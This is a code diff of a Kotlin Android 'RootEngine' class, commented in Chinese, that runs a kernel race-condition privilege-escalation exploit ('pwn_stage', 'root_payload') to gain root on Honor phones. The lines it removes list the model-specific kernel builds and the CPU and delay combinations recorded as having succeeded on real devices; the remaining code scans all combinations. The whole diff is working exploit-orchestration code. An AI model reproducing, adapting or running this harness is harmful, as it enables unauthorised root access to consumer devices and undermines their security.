@@ -971,14 +971,10 @@ object RootEngine {
         )
     }
 
-    /** 竞态模式：快速模式只跑各机型实机验证成功的固定组合；全量模式扫描所有组合。 */
-    enum class RaceMode { FAST, FULL_SCAN }
-
     /** 执行提权：后台 setsid 启动 pwn_stage，轮询结果。
-     *  FAST：按机型只跑写死的实机成功 CPU+delay 组合，每组跑满 8 组 lead/qlag；
-     *        任一组命中即结束，全部未命中直接失败，不再自动切全量。
-     *  FULL_SCAN：原有自动扫描模式，遍历所有 CPU 组合 + 时序。 */
-    fun runExploit(onProgress: (String) -> Unit, mode: RaceMode = RaceMode.FULL_SCAN): Result<Unit> = runCatching {
+     *  统一走全量扫描；payload 内部已把实机验证成功的 CPU/delay 组合前置，
+     *  既保留完整组合覆盖，又优先复现已知命中点。 */
+    fun runExploit(onProgress: (String) -> Unit): Result<Unit> = runCatching {
         fun killPwn() {
             exec("pkill -x pwn_stage 2>/dev/null; pkill -x root_payload 2>/dev/null")
         }
@@ -1022,7 +1018,7 @@ object RootEngine {
             if (piStat.isNotEmpty()) onProgress("门限统计:\n$piStat")
             if (stages.isNotEmpty()) onProgress("阶段采样:\n$stages")
         }
-        // 返回 true=成功；false=本阶段未命中（仅快速模式继续下一阶段）；异常=启动失败/卡死/全量失败。
+        // 返回 true=成功；false=本阶段未命中；异常=启动失败/卡死/全量失败。
         fun runStage(
             env: String, label: String, timeoutMs: Long, stallLimitMs: Long, fatalOnMiss: Boolean
         ): Boolean {
@@ -1163,71 +1159,11 @@ object RootEngine {
             return false
         }
 
-        if (mode == RaceMode.FAST) {
-            // 固定成功 delay + 8 pass 时序轮转。delay 个数必须为奇数，
-            // 这样每组 delay 在 8 个 pass 内都能轮遍 timing_table 的 8 组 lead/qlag。
-            // 同一机型的所有成功 delay 放在同一个进程里跑，避免中途重启导致端口/内核状态重置。
-            fun fixed(cpus: String, delays: String, note: String): Pair<String, String> =
-                "env REBIRTH_CPUS=$cpus REBIRTH_DELAYS=$delays REBIRTH_TIMING=1 REBIRTH_PASSES=8 " to note
-
-            // 90GT/MAG-AN00/PGT-AN00（kalama，5.15.194 gd1cdcc28f0f7）：
-            // {2,3,6,4} 的 4 个实机成功 delay 全部放在同一个进程里跑，
-            // 列表末尾重复 136 凑成奇数个，保证每个 delay 都轮遍 8 组 lead/qlag。
-            // 21:58 delay=136；12:57 delay=84；22:10 delay=56；22:53 delay=104。
-            val pKalama = listOf(
-                fixed("2,3,6,4", "136,56,84,104,136", "kalama {2,3,6,4} 四个实机成功 delay（单进程 40 次）")
-            )
-            // 荣耀 Magic5/MAA-AN00（crow，5.15.180 g8a5665422aad）：
-            // 实机 PWN_SUCCESS 参数是 {0,7,5,4} delay=160 lead=5000/qlag=0。
-            // 重复 5 次凑奇数列表，40 次机会提高 last-mile rmem 清零概率。
-            val pCrow = listOf(
-                fixed("0,7,5,4", "160,160,160,160,160", "crow {0,7,5,4} delay=160（单进程 40 次）")
-            )
-            // 荣耀200/ELI-AN00（crow，5.15.180 e5d92b9375d9）：
-            // Stage A 命中 delay=72、Stage B 命中 delay=44；同一 CPU 组合单进程跑完。
-            val pEli = listOf(
-                fixed("2,3,6,4", "72,44,72,44,72", "ELI {2,3,6,4} delay=72/44（Stage A/B 命中点）")
-            )
-            // 荣耀300/AMM-AN00（5.15.194 gef70c8ac1ab0，专属 pwn_stage_amm）：
-            // 09:49 实机 PWN_SUCCESS 出现在 {3,4,6,5} delay=80 lead=0/qlag=2000。
-            val pAmm = listOf(
-                fixed("3,4,6,5", "80,80,80,80,80", "荣耀300 {3,4,6,5} delay=80（单进程 40 次）")
-            )
-            // 5.10/ALI-AN00（parrot）：目前只有 16:37 半命中（pooo=1，rmem 未清零），
-            // 尚无 PWN_SUCCESS 样本；用该半命中点作为固定组合。
-            val p510 = listOf(
-                fixed("0,7,5,4", "144,144,144,144,144", "5.10 {0,7,5,4} delay=144（唯一半命中）")
-            )
-            val info = deviceInfo()
-            val board = try { android.os.Build.BOARD } catch (_: Throwable) { "" }
-            // 只跑本机已写死的固定成功组合；未知机型借用验证次数最多的 kalama 组合。
-            val known = when {
-                info.model == "ALI-AN00" || board == "parrot" -> p510
-                info.model == "MAA-AN00" -> pCrow
-                info.model == "ELI-AN00" -> pEli
-                info.model == "AMM-AN00" -> pAmm
-                info.model == "MAG-AN00" || info.model == "PGT-AN00" ||
-                    info.model == "PGT-AN10" || board == "kalama" -> pKalama
-                else -> pKalama
-            }
-            val fastProfiles = known.mapIndexed { i, (env, note) ->
-                env to "快速模式 ${i + 1}/${known.size}：$note，轮转 8 组时序…"
-            }
-            for ((env, label) in fastProfiles) {
-                // 单进程 5 个 delay × 8 pass 最多 40 次竞态，约 2 分钟；
-                // 给足 180s/60s，避免还没跑完固定组合就被看门狗掐掉。
-                if (runStage(env, label, 180_000L, 60_000L, fatalOnMiss = false)) return@runCatching
-            }
-            throw IllegalStateException(
-                "快速模式已跑完本机固定成功组合，未命中；如需全量扫描，请关闭快速模式后重试"
-            )
-        } else {
-            runStage(
-                "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
-                "启动 pwn_stage（自动适配 CPU 组合，可能需更久）…",
-                4 * 60 * 1000L, 20_000L, fatalOnMiss = true
-            )
-        }
+        runStage(
+            "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
+            "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
+            4 * 60 * 1000L, 20_000L, fatalOnMiss = true
+        )
     }
 
     /** root 下 dump 本次 kallsyms，并回传内容给 App（用于 host 侧或打包的 ko_patch） */
